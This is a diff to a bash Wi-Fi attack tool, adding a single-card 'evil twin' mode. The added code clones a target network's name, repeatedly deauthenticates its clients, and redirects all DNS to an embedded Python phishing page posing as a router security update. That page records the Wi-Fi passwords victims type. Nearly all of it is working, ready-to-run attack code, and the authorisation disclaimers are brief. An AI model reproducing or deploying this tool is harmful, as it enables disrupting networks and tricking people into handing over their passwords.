@@ -66,6 +66,12 @@ ${BOLD}WHAT IT DOES (Scan & attack, step by step)${RESET}
        3) PMKID           - clientless: ask the router for a PMKID directly
                             (no deauth, no connected device needed). Great
                             for networks with nobody currently connected.
+       4) Evil twin       - clones the target's SSID on your single card,
+                            deauths its clients toward the clone, and shows a
+                            fake "router update" page that asks for the Wi-Fi
+                            password. Needs dnsmasq + python3. Harassed
+                            clients sometimes type the real password in.
+                            For authorised tests only.
   5. ${BOLD}Deauth target${RESET} - you choose who gets kicked:
        - Blanket: broadcast deauth to the whole network (all devices).
        - Specific device: tdmon scans for connected clients, lists them,
@@ -85,11 +91,13 @@ ${BOLD}FILES IT WRITES (in /root/)${RESET}
   handshake_<net>_<time>.cap        raw captured handshake
   tdmon_<net>_<time>.hc22000        hashcat-ready file (export it anywhere)
   tdmon_hashcat_<net>.txt           hashcat result, if cracked locally
+  evil_twin_creds_<net>_<time>.tsv  passwords typed into the evil-twin portal
   (when a capture succeeds you can type your own name for it;
    press ENTER to keep the automatic name shown above.)
 
 ${BOLD}REQUIREMENTS${RESET}
   Root, a monitor-mode capable adapter, and the aircrack-ng suite.
+  Evil twin: dnsmasq and python3 (the rest is in the aircrack-ng suite).
   Optional for the GPU route: hashcat and hcxtools (hcxpcapngtool).
 
 ${BOLD}DISCLAIMER${RESET}
@@ -131,6 +139,11 @@ SCAN_STOP=0
 DEAUTH_STOP=0
 TARGET_CLIENT=""   # empty = blanket/broadcast deauth; otherwise a client MAC
 T_BSSID=""; T_CH=""; T_ESSID=""; T_CL=""
+
+# Evil twin (single card) runtime state
+ET_AP_PID=""; ET_DNS_PID=""; ET_WEB_PID=""; ET_DEAUTH_PID=""
+ET_IFACE=""; ET_CREDS=""; ET_STOPFLAG=""
+ET_AP_ADDR="192.168.66.1"
 
 # ----------------------------------------------------------------------------
 # Persistent settings  (~/.config/tdmon/)
@@ -413,6 +426,11 @@ cleanup() {
   trap '' INT TERM
   echo
   info "Cleaning up..."
+  [[ -n "$ET_DEAUTH_PID" ]] && { pkill -TERM -P "$ET_DEAUTH_PID" 2>/dev/null; kill "$ET_DEAUTH_PID" 2>/dev/null; }
+  [[ -n "$ET_WEB_PID"    ]] && kill "$ET_WEB_PID"    2>/dev/null
+  [[ -n "$ET_DNS_PID"    ]] && kill "$ET_DNS_PID"    2>/dev/null
+  [[ -n "$ET_AP_PID"     ]] && kill "$ET_AP_PID"     2>/dev/null
+  [[ -n "${ET_IFACE:-}"  ]] && ip link delete "$ET_IFACE" >/dev/null 2>&1
   [[ -n "$CAP_PID"  ]] && kill "$CAP_PID"  2>/dev/null
   [[ -n "$SCAN_PID" ]] && kill "$SCAN_PID" 2>/dev/null
   wait 2>/dev/null
@@ -664,7 +682,7 @@ select_target() {
 # Deauth + capture helpers
 # ----------------------------------------------------------------------------
 # Pull the "sent|acknowledged" ACK figure out of aireplay-ng output.
-last_acks() { grep -oE '\[ *[0-9]+\|[0-9]+ ACKs\]' <<<"$1" | tail -n1; }
+last_acks() { grep -oE '\[ *[0-9]+ *\| *[0-9]+ ACKs\]' <<<"$1" | tail -n1; }
 
 # Connected client MACs for the target, from the live capture CSV (one/line).
 target_clients() {
@@ -1001,6 +1019,370 @@ BOX
 }
 
 # ----------------------------------------------------------------------------
+# MODE 4 : evil twin (single card — airbase-ng clones the SSID, portal harvests)
+# ----------------------------------------------------------------------------
+# Connected client MACs for the target, taken from the SCAN csv (there is no
+# capture running in this mode — the monitor card is busy being an AP).
+scan_target_clients() {
+  local csv; csv="$(ls -t "${SCAN_PREFIX}"-*.csv 2>/dev/null | head -n1)"
+  [[ -z "$csv" ]] && return
+  awk -F',' -v tgt="$T_BSSID" '
+    function trim(s){ gsub(/^[ \t\r]+|[ \t\r]+$/,"",s); return s }
+    /^Station MAC,/{ sec=1; next } /^BSSID,/{ sec=0 }
+    sec==1 && NF>=6 { m=trim($1); a=trim($6); if (m ~ /:/ && toupper(a)==toupper(tgt)) print m }
+  ' "$csv"
+}
+
+# Devices currently on the twin: airbase association events vs DHCP leases.
+et_clients() {
+  local assoc=0 leases=0
+  if [[ -f "$WORK/airbase.log" ]]; then
+    assoc="$(awk '
+      function macof() { l=$0; sub(/.*Client /,"",l); sub(/ .*/,"",l); return l }
+      /Client [0-9a-fA-F:]+ disassociated/ { st[macof()]=0 }
+      /Client [0-9a-fA-F:]+ (re)?associated/ { st[macof()]=1 }
+      END { n=0; for (m in st) if (st[m]) n++; print n+0 }
+    ' "$WORK/airbase.log" 2>/dev/null)"
+  fi
+  [[ -f "$WORK/et.leases" ]] && \
+    leases="$(awk 'NF{n++} END{print n+0}' "$WORK/et.leases" 2>/dev/null)"
+  assoc="${assoc:-0}"; leases="${leases:-0}"
+  if (( leases > assoc )); then printf '%s' "$leases"; else printf '%s' "$assoc"; fi
+}
+
+# Background deauth loop. Brief bursts so the single radio can keep beaconing;
+# a flag file (checked each pass) lets the parent stop us even though a
+# backgrounded bash function runs in its own subshell with copied variables.
+et_deauth_loop() {
+  trap 'exit 0' INT TERM
+  local out c round=0
+  local -a cl
+  while [[ ! -f "$ET_STOPFLAG" ]]; do
+    round=$((round+1)); printf '%s\n' "$round" > "$WORK/et.rounds"
+    out=""
+    mapfile -t cl < <(scan_target_clients)
+    for c in "${cl[@]}"; do
+      [[ -z "$c" || -f "$ET_STOPFLAG" ]] && continue
+      out+="$(aireplay-ng --deauth 2 -a "$T_BSSID" -c "$c" "$MON" 2>&1)"$'\n'
+    done
+    [[ -f "$ET_STOPFLAG" ]] || out+="$(aireplay-ng --deauth 2 -a "$T_BSSID" "$MON" 2>&1)"
+    printf '%s' "$out" > "$WORK/et_deauth.log"
+    sleep 5
+  done
+}
+
+et_teardown() {
+  [[ -n "$ET_STOPFLAG" ]] && : > "$ET_STOPFLAG" 2>/dev/null
+  if [[ -n "$ET_DEAUTH_PID" ]]; then
+    pkill -TERM -P "$ET_DEAUTH_PID" 2>/dev/null
+    kill "$ET_DEAUTH_PID" 2>/dev/null
+    ET_DEAUTH_PID=""
+  fi
+  [[ -n "$ET_WEB_PID" ]] && { kill "$ET_WEB_PID" 2>/dev/null; ET_WEB_PID=""; }
+  [[ -n "$ET_DNS_PID" ]] && { kill "$ET_DNS_PID" 2>/dev/null; ET_DNS_PID=""; }
+  [[ -n "$ET_AP_PID"  ]] && { kill "$ET_AP_PID"  2>/dev/null; ET_AP_PID=""; }
+  sleep 1
+  [[ -n "$ET_IFACE" ]] && ip link delete "$ET_IFACE" >/dev/null 2>&1
+  ET_IFACE=""
+}
+
+do_evil_twin() {
+  logo
+  printf '%s' "$RED$BOLD"
+  cat <<'BOX'
+   ╔══════════════════════════════════════════════════════════════════╗
+   ║   EVIL TWIN — clone the AP, kick clients, catch the password     ║
+   ╚══════════════════════════════════════════════════════════════════╝
+BOX
+  printf '%s' "$RESET"
+  say "  ${GREY}We'll stand up a second '$T_ESSID' on your card, boot its clients off the${RESET}"
+  say "  ${GREY}real AP, and show them a 'router update' page that asks for the Wi-Fi${RESET}"
+  say "  ${GREY}password. Only for networks you own or are explicitly authorised to test.${RESET}"
+  say "  ${GREY}Single radio: beaconing and deauth share the card, so luring can be slow.${RESET}"
+  echo
+  printf '  Type %sYES%s to arm the twin: ' "$BOLD" "$RESET"
+  local c; read -r c
+  [[ "$c" == YES ]] || { warn "Wise choice. Back to the menu."; sleep 1; return; }
+
+  # --- prerequisites --------------------------------------------------------
+  local miss="" t
+  for t in airbase-ng dnsmasq python3; do
+    command -v "$t" >/dev/null 2>&1 || miss+="$t "
+  done
+  if [[ -n "$miss" ]]; then
+    warn "Missing for the evil twin: $miss"
+    if [[ " $miss " == *" airbase-ng "* ]]; then offer_install "aircrack-ng" "the aircrack-ng suite" || true; fi
+    if [[ " $miss " == *" dnsmasq "*    ]]; then offer_install "dnsmasq" "dnsmasq" || true; fi
+    if [[ " $miss " == *" python3 "*    ]]; then offer_install "python3" "python3" || true; fi
+    for t in airbase-ng dnsmasq python3; do
+      command -v "$t" >/dev/null 2>&1 || { err "$t is still missing — can't run the twin."; sleep 2; return; }
+    done
+  fi
+
+  [[ "$T_CH" =~ ^[0-9]+$ ]] || { err "Odd channel '$T_CH' — can't lock the twin. Back to menu."; sleep 1; return; }
+  if [[ "$T_ESSID" == "<hidden>" ]]; then
+    printf '  Hidden SSID — name to clone: '; read -r T_ESSID
+    [[ -z "$T_ESSID" ]] && { warn "No name, no twin."; sleep 1; return; }
+  fi
+
+  ET_CREDS="$WORK/evil_twin_creds.tsv"
+  ET_STOPFLAG="$WORK/et.stop"
+  rm -f "$ET_CREDS" "$ET_STOPFLAG" "$WORK/et_deauth.log" "$WORK/et.rounds" \
+        "$WORK/airbase.log" "$WORK/et.leases" "$WORK/dnsmasq.log" "$WORK/portal.log" 2>/dev/null
+
+  # --- the fake AP ----------------------------------------------------------
+  iw dev "$MON" set channel "$T_CH" 2>/dev/null
+  ip link show at0 >/dev/null 2>&1 && ip link delete at0 >/dev/null 2>&1
+  info "Raising the twin '$T_ESSID' on channel $T_CH (single card, monitor mode)"
+  printf '%s      airbase-ng -e "%s" -c %s -P %s%s\n' "$DIM" "$T_ESSID" "$T_CH" "$MON" "$RESET"
+  local -a AB=(airbase-ng)
+  command -v stdbuf >/dev/null 2>&1 && AB=(stdbuf -oL airbase-ng)
+  "${AB[@]}" -e "$T_ESSID" -c "$T_CH" -P "$MON" </dev/null >"$WORK/airbase.log" 2>&1 &
+  ET_AP_PID=$!
+  sleep 4
+  if ! kill -0 "$ET_AP_PID" 2>/dev/null; then
+    err "airbase-ng died before the twin was up. Last words:"
+    printf '%s' "$DIM"; tail -n 8 "$WORK/airbase.log" | sed 's/^/      /'; printf '%s\n' "$RESET"
+    sleep 2; return
+  fi
+  ET_IFACE="$(ip -o link show 2>/dev/null | awk -F': ' '$2 ~ /^at[0-9]+$/ {print $2; exit}')"
+  [[ -z "$ET_IFACE" ]] && ET_IFACE="$(grep -oE 'at[0-9]+' "$WORK/airbase.log" | head -n1)"
+  [[ -z "$ET_IFACE" ]] && ET_IFACE="at0"
+  if ! ip link show "$ET_IFACE" >/dev/null 2>&1; then
+    err "The tap interface ($ET_IFACE) never appeared — this driver may not do soft-AP in monitor mode."
+    printf '%s' "$DIM"; tail -n 8 "$WORK/airbase.log" | sed 's/^/      /'; printf '%s\n' "$RESET"
+    et_teardown; sleep 2; return
+  fi
+
+  ip link set "$ET_IFACE" up 2>/dev/null
+  ip addr flush dev "$ET_IFACE" 2>/dev/null
+  ip addr add "$ET_AP_ADDR/24" dev "$ET_IFACE" 2>/dev/null
+
+  # --- DHCP + DNS: every name resolves to the portal ------------------------
+  cat > "$WORK/dnsmasq.conf" <<EOF
+interface=$ET_IFACE
+bind-dynamic
+dhcp-range=192.168.66.10,192.168.66.200,255.255.255.0,12h
+dhcp-option=3,$ET_AP_ADDR
+dhcp-option=6,$ET_AP_ADDR
+dhcp-leasefile=$WORK/et.leases
+address=/#/$ET_AP_ADDR
+no-resolv
+no-hosts
+user=root
+log-queries
+log-dhcp
+pid-file=$WORK/dnsmasq.pid
+EOF
+  dnsmasq -C "$WORK/dnsmasq.conf" -k --log-facility="$WORK/dnsmasq.log" \
+          </dev/null >/dev/null 2>&1 &
+  ET_DNS_PID=$!
+  sleep 1
+  if ! kill -0 "$ET_DNS_PID" 2>/dev/null; then
+    err "dnsmasq wouldn't start (is something else already on port 53?)."
+    printf '%s' "$DIM"; tail -n 8 "$WORK/dnsmasq.log" 2>/dev/null | sed 's/^/      /'; printf '%s\n' "$RESET"
+    et_teardown; sleep 2; return
+  fi
+
+  # --- the harvest portal (generated in WORK, keeps tdmon a single file) ----
+  cat > "$WORK/portal.py" <<'PYEOF'
+#!/usr/bin/env python3
+import sys, html, datetime, urllib.parse
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+
+BIND = sys.argv[1] if len(sys.argv) > 1 else "192.168.66.1"
+PORT = int(sys.argv[2]) if len(sys.argv) > 2 else 80
+LOG  = sys.argv[3] if len(sys.argv) > 3 else "/tmp/creds.tsv"
+SSID = sys.argv[4] if len(sys.argv) > 4 else "WiFi"
+
+STYLE = """
+  :root{color-scheme:dark}
+  *{box-sizing:border-box}
+  body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;
+       font-family:-apple-system,Segoe UI,Roboto,Helvetica,Arial,sans-serif;
+       background:radial-gradient(circle at 20% 0%,#16324a,#0b1620 60%);color:#e8f1f8;padding:20px}
+  .card{width:min(92vw,420px);background:#101f2c;border:1px solid #23415a;border-radius:16px;
+        padding:28px 26px;box-shadow:0 24px 60px rgba(0,0,0,.45)}
+  .ico{width:52px;height:52px;border-radius:14px;display:flex;align-items:center;justify-content:center;
+       background:#0e2a3d;border:1px solid #2d5573;font-size:24px;margin-bottom:16px}
+  h1{font-size:20px;margin:0 0 8px}
+  p{line-height:1.5;color:#a9c2d4;font-size:14px;margin:0 0 18px}
+  .ssid{display:inline-block;padding:2px 8px;border-radius:6px;background:#0b2233;
+        border:1px solid #294b66;color:#dff2ff;font-weight:600}
+  label{display:block;font-size:12px;letter-spacing:.04em;text-transform:uppercase;color:#8fb0c7;margin-bottom:7px}
+  input{width:100%;padding:13px 14px;border-radius:10px;border:1px solid #2b4d68;
+        background:#0a1a26;color:#eaf6ff;font-size:16px;outline:none}
+  input:focus{border-color:#4d9ed6;box-shadow:0 0 0 3px rgba(77,158,214,.18)}
+  button{width:100%;margin-top:16px;padding:13px;border:0;border-radius:10px;cursor:pointer;
+         background:linear-gradient(180deg,#2f9be0,#1d74b0);color:#fff;font-size:15px;font-weight:700}
+  .foot{margin-top:16px;font-size:11px;color:#6f8fa6;text-align:center}
+"""
+
+PAGE = """<!doctype html><html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Wi-Fi Security Update</title><style>%s</style></head><body>
+<div class="card">
+  <div class="ico">&#128274;</div>
+  <h1>Wi-Fi Security Update</h1>
+  <p>Your router installed a security update and needs to verify the Wi-Fi password for
+     <span class="ssid">%s</span> before devices can reconnect.</p>
+  <form method="post" action="/login" autocomplete="off">
+    <label for="p">Wi-Fi password</label>
+    <input id="p" name="wifi_password" type="password" placeholder="Enter Wi-Fi password" required autofocus>
+    <button type="submit">Reconnect to the internet</button>
+  </form>
+  <div class="foot">Router firmware 2.4.1 &middot; Secure reconnect</div>
+</div></body></html>""" % (STYLE, html.escape(SSID))
+
+OKPAGE = """<!doctype html><html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Connection restored</title><style>%s</style></head><body>
+<div class="card">
+  <div class="ico">&#10004;</div>
+  <h1>Connection restored</h1>
+  <p>The password for <span class="ssid">%s</span> was verified. This window can be closed.</p>
+</div></body></html>""" % (STYLE, html.escape(SSID))
+
+class Handler(BaseHTTPRequestHandler):
+    def log_message(self, *args):
+        pass
+
+    def _send(self, code, body):
+        data = body.encode("utf-8")
+        self.send_response(code)
+        self.send_header("Content-Type", "text/html; charset=utf-8")
+        self.send_header("Content-Length", str(len(data)))
+        self.send_header("Cache-Control", "no-store")
+        self.end_headers()
+        self.wfile.write(data)
+
+    def do_GET(self):
+        self._send(200, PAGE)
+
+    def do_POST(self):
+        try:
+            length = int(self.headers.get("Content-Length") or 0)
+        except ValueError:
+            length = 0
+        raw = self.rfile.read(min(length, 8192)).decode("utf-8", "replace")
+        form = urllib.parse.parse_qs(raw)
+        pw = (form.get("wifi_password") or form.get("password") or [""])[0]
+        if pw:
+            with open(LOG, "a", encoding="utf-8") as fh:
+                fh.write("\t".join([
+                    datetime.datetime.now().isoformat(timespec="seconds"),
+                    self.client_address[0],
+                    pw.replace("\t", " ").replace("\n", " ").strip(),
+                    (self.headers.get("User-Agent") or "").replace("\t", " ").replace("\n", " "),
+                ]) + "\n")
+            self._send(200, OKPAGE)
+        else:
+            self._send(400, PAGE)
+
+if __name__ == "__main__":
+    ThreadingHTTPServer((BIND, PORT), Handler).serve_forever()
+PYEOF
+
+  python3 -u "$WORK/portal.py" "$ET_AP_ADDR" 80 "$ET_CREDS" "$T_ESSID" \
+          </dev/null >"$WORK/portal.log" 2>&1 &
+  ET_WEB_PID=$!
+  sleep 1
+  if ! kill -0 "$ET_WEB_PID" 2>/dev/null; then
+    err "The capture portal couldn't bind ${ET_AP_ADDR}:80."
+    printf '%s' "$DIM"; tail -n 5 "$WORK/portal.log" | sed 's/^/      /'; printf '%s\n' "$RESET"
+    et_teardown; sleep 2; return
+  fi
+
+  # --- automatic deauth, in the background ----------------------------------
+  et_deauth_loop &
+  ET_DEAUTH_PID=$!
+
+  # --- live dashboard --------------------------------------------------------
+  ET_STOP=0
+  trap 'ET_STOP=1' INT
+  local start; start=$(date +%s)
+  local got=0 total=0
+  while (( ET_STOP == 0 )); do
+    total=0; [[ -s "$ET_CREDS" ]] && total="$(awk -F'\t' 'NF{n++} END{print n+0}' "$ET_CREDS")"
+    local lg_ts="" lg_ip="" lg_pw=""
+    if (( total > 0 )); then
+      IFS=$'\t' read -r lg_ts lg_ip lg_pw _ < <(tail -n1 "$ET_CREDS")
+    fi
+    local cl rounds acks
+    cl="$(et_clients)"
+    rounds=0; [[ -f "$WORK/et.rounds" ]] && rounds="$(cat "$WORK/et.rounds" 2>/dev/null)"
+    acks="$(grep -oE '\[ *[0-9]+ *\| *[0-9]+ ACKs\]' "$WORK/et_deauth.log" 2>/dev/null | tail -n1)"
+    [[ -z "$acks" ]] && acks="(no ack yet)"
+
+    logo
+    ok "EVIL TWIN LIVE  —  $T_ESSID"
+    printf '      Twin     : %s%s%s   channel %s   iface %s   %s(open network)%s\n' \
+      "$BOLD" "$T_ESSID" "$RESET" "$T_CH" "$ET_IFACE" "$GREY" "$RESET"
+    printf '      Uptime   : %s%ss%s   clients on twin: %s%s%s   deauth rounds: %s%s%s\n' \
+      "$BOLD" "$(( $(date +%s) - start ))" "$RESET" \
+      "$GREEN$BOLD" "${cl:-0}" "$RESET" "$BOLD" "${rounds:-0}" "$RESET"
+    printf '      Last ACK : %s%s%s   portal: http://%s\n' "$GREEN$BOLD" "$acks" "$RESET" "$ET_AP_ADDR"
+    if (( total > 0 )); then
+      printf '      Password : %s%s%s   %s(from %s at %s · %d capture(s))%s\n' \
+        "$GREEN$BOLD" "$lg_pw" "$RESET" "$GREY" "$lg_ip" "$lg_ts" "$total" "$RESET"
+    else
+      printf '      Password : %swaiting for a victim to type it...%s\n' "$YELLOW" "$RESET"
+    fi
+    echo
+    say "  ${GREY}What the twin is muttering:${RESET}"
+    printf '%s' "$DIM"; tail -n 4 "$WORK/airbase.log" 2>/dev/null | sed 's/^/      /'; printf '%s' "$RESET"
+    echo
+    say "  ${GREY}Deauth bursts:${RESET}"
+    printf '%s' "$DIM"; tail -n 4 "$WORK/et_deauth.log" 2>/dev/null | sed 's/^/      /'; printf '%s' "$RESET"
+    echo
+    printf '  %sCtrl+C%s to fold the twin and return to the main menu.\n' "$YELLOW$BOLD" "$RESET"
+
+    if (( total > 0 && got == 0 )); then
+      got=1; bell
+      echo; printf '%s' "$GREEN$BOLD"
+      cat <<'BOX'
+  ╔══════════════════════════════════════════════╗
+  ║   ✓  PASSWORD HARVESTED. THE DOOR IS OPEN.   ║
+  ╚══════════════════════════════════════════════╝
+BOX
+      printf '%s' "$RESET"
+    fi
+    sleep 2
+  done
+  trap 'exit 130' INT
+
+  total=0; [[ -s "$ET_CREDS" ]] && total="$(awk -F'\t' 'NF{n++} END{print n+0}' "$ET_CREDS")"
+  et_teardown
+  echo
+  if (( total > 0 )); then
+    local dir out; dir="$(loot_dir)"
+    out="$dir/evil_twin_${T_ESSID//[^A-Za-z0-9_-]/_}_$(date +%Y%m%d_%H%M%S).tsv"
+    if cp "$ET_CREDS" "$out" 2>/dev/null; then
+      chmod 600 "$out" 2>/dev/null
+      ok "Harvest stashed at: ${BOLD}$out${RESET}"
+    fi
+    echo
+    printf '%s' "$GREEN$BOLD"
+    cat <<'BOX'
+  ╔═══════════════════════════════════════════════════════════╗
+  ║   ✓  EVIL TWIN DONE. PASSWORDS IN THE BAG.               ║
+  ╚═══════════════════════════════════════════════════════════╝
+BOX
+    printf '%s' "$RESET"
+    printf '      Network : %s\n' "$T_ESSID"
+    while IFS=$'\t' read -r lg_ts lg_ip lg_pw _; do
+      [[ -z "$lg_pw" ]] && continue
+      printf '      %s  %-15s  %s%s%s\n' "$lg_ts" "$lg_ip" "$GREEN$BOLD" "$lg_pw" "$RESET"
+    done < "$ET_CREDS"
+    bell
+  else
+    warn "Twin folded. Nobody typed the password this time."
+  fi
+  rm -f "$ET_STOPFLAG" 2>/dev/null
+  sleep 1
+}
+
+# ----------------------------------------------------------------------------
 # Find the bundled South-Indian wordlist (installed or in-repo).
 # ----------------------------------------------------------------------------
 # Resolve a bundled wordlist by filename (installed path or in-repo).
@@ -1171,7 +1553,7 @@ post_menu() {
 # ----------------------------------------------------------------------------
 
 # ----------------------------------------------------------------------------
-# Scan & attack  (scan -> pick target -> deauth / capture / PMKID)
+# Scan & attack  (scan -> pick target -> deauth / capture / PMKID / evil twin)
 # ----------------------------------------------------------------------------
 scan_and_attack() {
   if ! command -v iw >/dev/null 2>&1; then
@@ -1203,13 +1585,14 @@ scan_and_attack() {
       say "  How much chaos today?"
       printf '    %s1%s) Just the vandalism      %s(deauth only — kick devices off)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
       printf '    %s2%s) The full heist          %s(capture handshake, then crack)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
-      printf '    %s3%s) The quiet pickpocket     %s(clientless PMKID — no deauth, no client)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
+      printf '    %s3%s) The quiet pickpocket    %s(clientless PMKID — no deauth, no client)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
+      printf '    %s4%s) The evil twin           %s(clone the SSID on one card, harvest the password)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
       printf '    %sb%s) Back to the target list\n\n' "$BOLD" "$RESET"
       MODE=""
       while true; do
-        printf '  %sPick 1, 2, 3 or b:%s ' "$BOLD" "$RESET"; read -r MODE
-        [[ "$MODE" =~ ^[123bB]$ ]] && break
-        warn "1, 2, 3, or b to go back."
+        printf '  %sPick 1, 2, 3, 4 or b:%s ' "$BOLD" "$RESET"; read -r MODE
+        [[ "$MODE" =~ ^[1234bB]$ ]] && break
+        warn "1, 2, 3, 4, or b to go back."
       done
       [[ "$MODE" == b || "$MODE" == B ]] && continue   # back to target list
 
@@ -1217,6 +1600,7 @@ scan_and_attack() {
         1) do_deauth_only ;;
         2) do_capture_crack ;;
         3) do_pmkid ;;
+        4) do_evil_twin ;;
       esac
 
       post_menu; pm=$?
@@ -1376,7 +1760,7 @@ settings_menu() {
 while true; do
   logo
   say "  ${BOLD}Home — what are we doing?${RESET}"; echo
-  printf '    %s1%s) Scan & attack             %s(find a target → deauth / capture / PMKID)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
+  printf '    %s1%s) Scan & attack             %s(find a target → deauth / capture / PMKID / evil twin)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
   printf '    %s2%s) Crack an existing capture %s(offline — .cap / .pcapng / .hc22000)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
   printf '    %s3%s) Settings\n' "$BOLD" "$RESET"
   printf '    %sh%s) Help      %sq%s) Quit\n\n' "$BOLD" "$RESET" "$BOLD" "$RESET"
